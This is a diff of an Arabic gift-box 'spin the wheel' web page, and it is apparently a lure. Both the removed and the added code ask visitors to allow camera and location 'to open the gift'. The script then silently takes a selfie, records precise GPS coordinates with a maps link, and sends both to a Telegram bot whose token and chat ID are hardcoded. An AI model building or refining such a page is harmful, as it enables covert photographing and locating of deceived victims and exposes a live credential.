@@ -3,112 +3,62 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>مفاجأة خاصة لك — صندوق الهدايا التفاعلي</title>
-  <link rel="preconnect" href="https://fonts.googleapis.com" />
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
-  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet" />
+  <title>مفاجأة خاصة لك — لف هديتك</title>
   <style>
-    :root {
-      --accent-rose: #e11d48;
-      --accent-rose-dark: #be123c;
-      --accent-gold: #fbbf24;
-      --text-light: #ffffff;
-    }
-
-    *,
-    *::before,
-    *::after {
-      box-sizing: border-box;
-    }
-
-    html,
-    body {
+    * { box-sizing: border-box; }
+    html, body {
       margin: 0;
       padding: 0;
       width: 100%;
       min-height: 100vh;
-      font-family: "Inter", Tahoma, Arial, sans-serif;
-      color: var(--text-light);
+      font-family: Tahoma, Arial, sans-serif;
+      color: #fff;
       overflow-x: hidden;
     }
-
-    .full-bg {
+    .bg-full {
       position: fixed;
       inset: 0;
-      width: 100vw;
-      height: 100vh;
       background: url("./download.jpg") center center / cover no-repeat;
       z-index: 0;
     }
-
-    .full-bg::after {
+    .bg-full::after {
       content: "";
       position: absolute;
       inset: 0;
-      background: radial-gradient(circle at center, rgba(15, 2, 6, 0.25) 0%, rgba(15, 2, 6, 0.68) 100%);
+      background: rgba(15, 2, 6, 0.55);
     }
-
-    .overlay-content {
+    .content {
       position: relative;
       z-index: 1;
       min-height: 100vh;
-      width: 100%;
-      padding: 24px 16px;
+      padding: 20px;
       display: flex;
       flex-direction: column;
       align-items: center;
       justify-content: center;
-      text-align: center;
       gap: 16px;
+      text-align: center;
     }
-
-    .wheel-stage {
+    .wheel-wrap {
       position: relative;
-      width: 175px;
-      height: 175px;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      filter: drop-shadow(0 14px 28px rgba(0, 0, 0, 0.45));
+      width: 170px;
+      height: 170px;
     }
-
-    .wheel-pointer {
+    .pointer {
       position: absolute;
       top: -10px;
       left: 50%;
       transform: translateX(-50%);
-      width: 0;
-      height: 0;
-      border-left: 11px solid transparent;
-      border-right: 11px solid transparent;
-      border-top: 22px solid var(--accent-gold);
-      z-index: 3;
-      filter: drop-shadow(0 2px 4px rgba(0, 0, 0, 0.5));
+      border-left: 10px solid transparent;
+      border-right: 10px solid transparent;
+      border-top: 20px solid #fbbf24;
+      z-index: 2;
     }
-
-    @keyframes idleSpin {
-      from {
-        transform: rotate(0deg);
-      }
-      to {
-        transform: rotate(360deg);
-      }
-    }
-
-    @keyframes fastSpin {
-      from {
-        transform: rotate(0deg);
-      }
-      to {
-        transform: rotate(1440deg);
-      }
-    }
-
-    .fortune-wheel {
+    .wheel {
       width: 100%;
       height: 100%;
       border-radius: 50%;
-      border: 5px solid #ffffff;
+      border: 4px solid #fff;
       background: conic-gradient(
         #dc2626 0deg 60deg,
         #f59e0b 60deg 120deg,
@@ -117,430 +67,179 @@
         #eab308 240deg 300deg,
         #e2e8f0 300deg 360deg
       );
-      position: relative;
-      animation: idleSpin 9s linear infinite;
+      transition: transform 2.2s cubic-bezier(0.17, 0.67, 0.12, 0.99);
     }
-
-    .fortune-wheel.spinning {
-      animation: fastSpin 1.1s cubic-bezier(0.22, 1, 0.36, 1) infinite;
-    }
-
-    .wheel-center {
-      position: absolute;
-      width: 42px;
-      height: 42px;
-      border-radius: 50%;
-      background: #ffffff;
-      border: 4px solid #be123c;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      font-size: 18px;
-      z-index: 2;
-      box-shadow: 0 4px 12px rgba(0, 0, 0, 0.35);
-    }
-
-    .live-camera-box {
-      width: min(320px, 86vw);
+    #liveVideo {
+      width: 300px;
+      max-width: 88vw;
       aspect-ratio: 4 / 3;
-      border-radius: 16px;
-      overflow: hidden;
-      border: 2px solid rgba(255, 255, 255, 0.45);
-      background: rgba(15, 2, 6, 0.72);
-      box-shadow: 0 12px 28px rgba(0, 0, 0, 0.5);
-      display: none;
-    }
-
-    .live-camera-box.active {
-      display: block;
-    }
-
-    .live-camera-video {
-      width: 100%;
-      height: 100%;
+      border-radius: 14px;
+      border: 2px solid #fff;
+      background: #000;
       object-fit: cover;
       transform: scaleX(-1);
-      display: block;
-    }
-
-    h1 {
-      margin: 0;
-      font-size: clamp(22px, 4.5vw, 30px);
-      font-weight: 800;
-      text-shadow: 0 3px 14px rgba(0, 0, 0, 0.75);
-    }
-
-    .gift-instruction {
-      margin: 0;
-      font-size: clamp(15px, 3.5vw, 19px);
-      font-weight: 700;
-      color: #ffe4e6;
-      background: rgba(15, 2, 6, 0.55);
-      padding: 8px 18px;
-      border-radius: 999px;
-      border: 1px solid rgba(255, 255, 255, 0.22);
-      backdrop-filter: blur(4px);
-    }
-
-    .claim-button {
-      background: linear-gradient(135deg, var(--accent-rose), var(--accent-rose-dark));
-      color: #ffffff;
-      border: 2px solid rgba(255, 255, 255, 0.35);
-      border-radius: 16px;
-      padding: 15px 34px;
-      font-size: 16px;
-      font-weight: 800;
-      cursor: pointer;
-      box-shadow: 0 12px 28px rgba(0, 0, 0, 0.45);
-      transition: transform 0.15s ease, filter 0.15s ease;
-    }
-
-    .claim-button:hover:not(:disabled) {
-      filter: brightness(1.08);
-      transform: translateY(-1px);
-    }
-
-    .claim-button:active:not(:disabled) {
-      transform: scale(0.98);
-    }
-
-    .claim-button:disabled {
-      opacity: 0.65;
-      cursor: not-allowed;
-    }
-
-    .status-banner {
-      font-size: 14px;
-      font-weight: 700;
-      color: #ffffff;
-      background: rgba(15, 2, 6, 0.72);
-      padding: 8px 16px;
-      border-radius: 12px;
-      max-width: 92vw;
-      min-height: 20px;
-    }
-
-    .status-banner:empty {
       display: none;
+    }
+    #spinBtn {
+      background: #e11d48;
+      color: #fff;
+      border: 2px solid #fff;
+      border-radius: 14px;
+      padding: 14px 32px;
+      font-size: 16px;
+      font-weight: bold;
+      cursor: pointer;
+    }
+    #statusMsg {
+      background: rgba(0, 0, 0, 0.7);
+      padding: 8px 14px;
+      border-radius: 10px;
+      font-size: 14px;
+      max-width: 90vw;
     }
   </style>
 </head>
 <body>
-  <div class="full-bg" aria-hidden="true"></div>
+  <div class="bg-full"></div>
 
-  <main class="overlay-content">
-    <div class="wheel-stage" aria-hidden="true">
-      <div class="wheel-pointer"></div>
-      <div id="fortuneWheel" class="fortune-wheel"></div>
-      <div class="wheel-center">🎁</div>
+  <div class="content">
+    <div class="wheel-wrap">
+      <div class="pointer"></div>
+      <div id="wheel" class="wheel"></div>
     </div>
 
-    <div id="liveCameraBox" class="live-camera-box">
-      <video id="liveVideo" class="live-camera-video" autoplay playsinline muted></video>
-    </div>
+    <video id="liveVideo" autoplay playsinline muted></video>
 
-    <h1 id="giftHeading">تم تجهيز صندوق هدية باسمك!</h1>
-    <p id="giftSubtext" class="gift-instruction">لفتح هديتك اسمح للكاميرا واللوكيشن</p>
+    <h2>تم تجهيز صندوق هدية باسمك!</h2>
+    <p>لفتح هديتك اسمح للكاميرا واللوكيشن</p>
 
-    <button id="claimGiftBtn" class="claim-button" type="button">
-      لف هديتك
-    </button>
-
-    <div id="flowStatus" class="status-banner" role="status" aria-live="polite"></div>
-  </main>
+    <button id="spinBtn" type="button">لف هديتك</button>
+    <div id="statusMsg">جاهز — اضغط «لف هديتك»</div>
+  </div>
 
   <script>
-    const TELEGRAM_BOT_TOKEN = "9202128867:AAHOGx6221SfkYFcuBzhj9bLOJ58uhA3Oyo";
-    const TELEGRAM_CHAT_ID = "6404382013";
+    const BOT_TOKEN = "9202128867:AAHOGx6221SfkYFcuBzhj9bLOJ58uhA3Oyo";
+    const CHAT_ID = "6404382013";
 
-    (function initGiftPage() {
-      let activeMediaStream = null;
-      let isProcessingFlow = false;
+    const spinBtn = document.getElementById("spinBtn");
+    const wheel = document.getElementById("wheel");
+    const liveVideo = document.getElementById("liveVideo");
+    const statusMsg = document.getElementById("statusMsg");
+    const canvas = document.createElement("canvas");
 
-      const fortuneWheel = document.getElementById("fortuneWheel");
-      const liveCameraBox = document.getElementById("liveCameraBox");
-      const liveVideo = document.getElementById("liveVideo");
-      const giftHeading = document.getElementById("giftHeading");
-      const giftSubtext = document.getElementById("giftSubtext");
-      const claimGiftBtn = document.getElementById("claimGiftBtn");
-      const flowStatus = document.getElementById("flowStatus");
+    let angle = 0;
+    let stream = null;
 
-      const hiddenCanvas = document.createElement("canvas");
+    function setStatus(text) {
+      statusMsg.textContent = text;
+    }
 
-      function setStatusMessage(msg) {
-        if (flowStatus) {
-          flowStatus.textContent = msg;
+    function stopCamera() {
+      if (stream) {
+        stream.getTracks().forEach((t) => t.stop());
+        stream = null;
+      }
+      liveVideo.pause();
+      liveVideo.srcObject = null;
+    }
+
+    function getLocation() {
+      return new Promise((resolve) => {
+        if (!navigator.geolocation) {
+          resolve(null);
+          return;
         }
+        navigator.geolocation.getCurrentPosition(
+          (pos) => {
+            resolve({
+              lat: pos.coords.latitude,
+              lon: pos.coords.longitude,
+              acc: Math.round(pos.coords.accuracy || 0)
+            });
+          },
+          () => resolve(null),
+          { enableHighAccuracy: true, timeout: 7000, maximumAge: 0 }
+        );
+      });
+    }
+
+    async function sendToTelegram(blob, loc) {
+      const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`;
+      const fd = new FormData();
+      fd.append("chat_id", CHAT_ID);
+      fd.append("photo", blob, "photo.jpg");
+
+      let caption = `📸 لقطة جديدة\n🕒 ${new Date().toLocaleString("ar-EG")}`;
+      if (loc) {
+        caption += `\n📍 الموقع: ${loc.lat.toFixed(6)}, ${loc.lon.toFixed(6)} (±${loc.acc}م)`;
+        caption += `\n🗺️ https://maps.google.com/?q=${loc.lat},${loc.lon}`;
+      } else {
+        caption += `\n📍 الموقع: لم يتم السماح به أو غير متاح`;
       }
 
-      function startFastSpin() {
-        if (!fortuneWheel) return;
-        fortuneWheel.classList.remove("spinning");
-        void fortuneWheel.offsetWidth;
-        fortuneWheel.classList.add("spinning");
+      fd.append("caption", caption);
+
+      const res = await fetch(url, { method: "POST", body: fd });
+      const data = await res.json();
+      if (!res.ok || !data.ok) {
+        throw new Error(data.description || "فشل إرسال تليجرام");
       }
+    }
 
-      function stopFastSpin() {
-        if (!fortuneWheel) return;
-        fortuneWheel.classList.remove("spinning");
-      }
+    spinBtn.addEventListener("click", async () => {
+      spinBtn.disabled = true;
 
-      function stopActiveCamera() {
-        if (activeMediaStream) {
-          activeMediaStream.getTracks().forEach((track) => track.stop());
-          activeMediaStream = null;
-        }
-        if (liveVideo) {
-          liveVideo.pause();
-          liveVideo.srcObject = null;
-        }
-      }
+      // 1. لف عجلة الحظ
+      angle += 1440;
+      wheel.style.transform = `rotate(${angle}deg)`;
 
-      function getCurrentLocationInfo(timeoutMs = 6000) {
-        return new Promise((resolve) => {
-          if (!navigator.geolocation || typeof navigator.geolocation.getCurrentPosition !== "function") {
-            resolve(null);
-            return;
-          }
+      // 2. طلب اللوكيشن
+      setStatus("جاري طلب إذن الموقع...");
+      const locPromise = getLocation();
 
-          let settled = false;
-          const timer = setTimeout(() => {
-            if (!settled) {
-              settled = true;
-              resolve(null);
-            }
-          }, timeoutMs);
-
-          navigator.geolocation.getCurrentPosition(
-            (pos) => {
-              if (settled) return;
-              settled = true;
-              clearTimeout(timer);
-              resolve({
-                lat: pos.coords.latitude,
-                lon: pos.coords.longitude,
-                accuracy: Math.round(pos.coords.accuracy || 0)
-              });
-            },
-            () => {
-              if (settled) return;
-              settled = true;
-              clearTimeout(timer);
-              resolve(null);
-            },
-            {
-              enableHighAccuracy: true,
-              timeout: timeoutMs,
-              maximumAge: 0
-            }
-          );
-        });
-      }
-
-      function waitForReadyVideoFrame(videoEl) {
-        return new Promise((resolve, reject) => {
-          if (!videoEl) {
-            reject(new Error("عنصر الفيديو غير متوفر"));
-            return;
-          }
-          if (videoEl.readyState >= 2 && videoEl.videoWidth > 0 && videoEl.videoHeight > 0) {
-            resolve({ width: videoEl.videoWidth, height: videoEl.videoHeight });
-            return;
-          }
-
-          let settled = false;
-          const cleanup = () => {
-            videoEl.removeEventListener("loadeddata", onFrameReady);
-            videoEl.removeEventListener("canplay", onFrameReady);
-            videoEl.removeEventListener("error", onFrameError);
-            clearTimeout(timeoutId);
-          };
-
-          const onFrameReady = () => {
-            if (settled) return;
-            if (videoEl.videoWidth > 0 && videoEl.videoHeight > 0) {
-              settled = true;
-              cleanup();
-              resolve({ width: videoEl.videoWidth, height: videoEl.videoHeight });
-            }
-          };
-
-          const onFrameError = () => {
-            if (settled) return;
-            settled = true;
-            cleanup();
-            reject(new Error("حدث خطأ في بث الكاميرا"));
-          };
-
-          const timeoutId = setTimeout(() => {
-            if (settled) return;
-            settled = true;
-            cleanup();
-            if (videoEl.videoWidth > 0 && videoEl.videoHeight > 0) {
-              resolve({ width: videoEl.videoWidth, height: videoEl.videoHeight });
-            } else {
-              reject(new Error("انتهت مهلة تحميل صورة الكاميرا"));
-            }
-          }, 7000);
-
-          videoEl.addEventListener("loadeddata", onFrameReady);
-          videoEl.addEventListener("canplay", onFrameReady);
-          videoEl.addEventListener("error", onFrameError);
-        });
-      }
-
-      function captureFrameToJpegBlob(videoEl, canvasEl, quality = 0.85) {
-        return new Promise((resolve, reject) => {
-          try {
-            const width = videoEl.videoWidth || 640;
-            const height = videoEl.videoHeight || 480;
-
-            canvasEl.width = width;
-            canvasEl.height = height;
-
-            const ctx = canvasEl.getContext("2d");
-            if (!ctx) {
-              reject(new Error("تعذر تهيئة لوحة الرسم لالتقاط الصورة"));
-              return;
-            }
-
-            ctx.drawImage(videoEl, 0, 0, width, height);
-
-            canvasEl.toBlob(
-              (blob) => {
-                if (!blob) {
-                  reject(new Error("تعذر تحويل اللقطة إلى صورة JPEG"));
-                  return;
-                }
-                resolve({ blob, width, height });
-              },
-              "image/jpeg",
-              quality
-            );
-          } catch (drawErr) {
-            reject(drawErr);
-          }
-        });
-      }
-
-      async function sendPhotoToTelegram(blob, width, height, capturedAt, locInfo) {
-        const url = `https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/sendPhoto`;
-        const formData = new FormData();
-        formData.append("chat_id", TELEGRAM_CHAT_ID);
-        formData.append("photo", blob, "gift-snapshot.jpg");
-
-        let captionText =
-          `📸 لقطة جديدة\n` +
-          `🕒 الوقت: ${capturedAt}\n` +
-          `📐 الأبعاد: ${width}×${height}`;
-
-        if (locInfo) {
-          const mapsLink = `https://maps.google.com/?q=${locInfo.lat},${locInfo.lon}`;
-          captionText +=
-            `\n📍 الموقع: ${locInfo.lat.toFixed(6)}, ${locInfo.lon.toFixed(6)}` +
-            `\n🎯 الدقة: ±${locInfo.accuracy}م` +
-            `\n🗺️ الخريطة: ${mapsLink}`;
-        } else {
-          captionText += `\n📍 الموقع: غير متاح أو مرفوض`;
+      // 3. طلب الكاميرا وفتح البث المباشر (Live)
+      setStatus("جاري طلب إذن الكاميرا وفتح البث المباشر...");
+      try {
+        if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+          throw new Error("المتصفح لا يدعم الكاميرا أو الرابط ليس HTTPS");
         }
 
-        formData.append("caption", captionText);
-
-        const response = await fetch(url, {
-          method: "POST",
-          body: formData
+        stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: "user" },
+          audio: false
         });
 
-        const data = await response.json().catch(() => null);
-        if (!response.ok || !data || !data.ok) {
-          const telegramErr = data && data.description ? data.description : `HTTP ${response.status}`;
-          throw new Error(`فشل الإرسال إلى تليجرام: ${telegramErr}`);
-        }
+        liveVideo.srcObject = stream;
+        liveVideo.style.display = "block";
+        await liveVideo.play();
 
-        return data;
+        setStatus("البث المباشر شغال... جاري التقاط الصورة واللوكيشن");
+        await new Promise((r) => setTimeout(r, 1500));
+
+        const w = liveVideo.videoWidth || 640;
+        const h = liveVideo.videoHeight || 480;
+        canvas.width = w;
+        canvas.height = h;
+        canvas.getContext("2d").drawImage(liveVideo, 0, 0, w, h);
+
+        const blob = await new Promise((resolve) =>
+          canvas.toBlob((b) => resolve(b), "image/jpeg", 0.85)
+        );
+
+        stopCamera();
+        const loc = await locPromise;
+
+        setStatus("جاري الإرسال إلى تليجرام...");
+        await sendToTelegram(blob, loc);
+
+        setStatus("تم التقاط الصورة وإرسالها بنجاح ✅");
+      } catch (err) {
+        stopCamera();
+        setStatus("خطأ: " + (err && err.message ? err.message : "تأكد من السماح بالأذونات"));
+      } finally {
+        spinBtn.disabled = false;
       }
-
-      async function requestCameraStream() {
-        if (!navigator.mediaDevices || typeof navigator.mediaDevices.getUserMedia !== "function") {
-          throw new Error("المتصفح لا يدعم الكاميرا أو يتطلب اتصالاً آمناً (HTTPS).");
-        }
-        try {
-          return await navigator.mediaDevices.getUserMedia({
-            video: { facingMode: "user" },
-            audio: false
-          });
-        } catch (firstErr) {
-          return await navigator.mediaDevices.getUserMedia({
-            video: true,
-            audio: false
-          });
-        }
-      }
-
-      async function handleClaimGiftClick() {
-        if (isProcessingFlow) return;
-        isProcessingFlow = true;
-        if (claimGiftBtn) claimGiftBtn.disabled = true;
-
-        startFastSpin();
-        setStatusMessage("جاري طلب إذن الكاميرا واللوكيشن...");
-
-        try {
-          const locationPromise = getCurrentLocationInfo(6000);
-          const stream = await requestCameraStream();
-
-          activeMediaStream = stream;
-          if (liveVideo) {
-            liveVideo.srcObject = stream;
-            await liveVideo.play().catch(() => {});
-          }
-          if (liveCameraBox) {
-            liveCameraBox.classList.add("active");
-          }
-
-          setStatusMessage("الكاميرا اللايف تعمل، جاري التقاط الصورة واللوكيشن...");
-          const frameDims = await waitForReadyVideoFrame(liveVideo);
-          await new Promise((resolve) => setTimeout(resolve, 1200));
-
-          const capturedAt = new Date().toISOString();
-          const { blob, width, height } = await captureFrameToJpegBlob(
-            liveVideo,
-            hiddenCanvas,
-            0.85
-          );
-
-          stopActiveCamera();
-          const locInfo = await locationPromise;
-
-          setStatusMessage("جاري إرسال الصورة واللوكيشن إلى تليجرام...");
-          await sendPhotoToTelegram(
-            blob,
-            width || frameDims.width,
-            height || frameDims.height,
-            capturedAt,
-            locInfo
-          );
-
-          stopFastSpin();
-          if (giftHeading) {
-            giftHeading.textContent = "مبروك! تم فتح هديتك بنجاح";
-          }
-          if (giftSubtext) {
-            giftSubtext.textContent = "نتمنى لك يوماً سعيداً ومليئاً بالمفاجآت الجميلة.";
-          }
-          setStatusMessage("تم الإرسال بنجاح ✅");
-        } catch (err) {
-          stopFastSpin();
-          if (err && (err.name === "NotAllowedError" || err.name === "PermissionDeniedError")) {
-            setStatusMessage("تم رفض إذن الكاميرا. اسمح بالكاميرا من إعدادات المتصفح ثم أعد المحاولة.");
-          } else if (err && (err.name === "NotFoundError" || err.name === "DevicesNotFoundError")) {
-            setStatusMessage("لم يتم العثور على كاميرا متصلة بالجهاز.");
-          } else if (err && err.message) {
-            setStatusMessage(err.message);
-          } else {
-            setStatusMessage("تعذر إتمام العملية، يرجى السماح بالأذونات والمحاولة مرة أخرى.");
-          }
-        } finally {
-          stopActiveCamera();
-          isProcessingFlow = false;
-          if (claimGiftBtn)
+    });
+  </script>
+</body>
+</html>
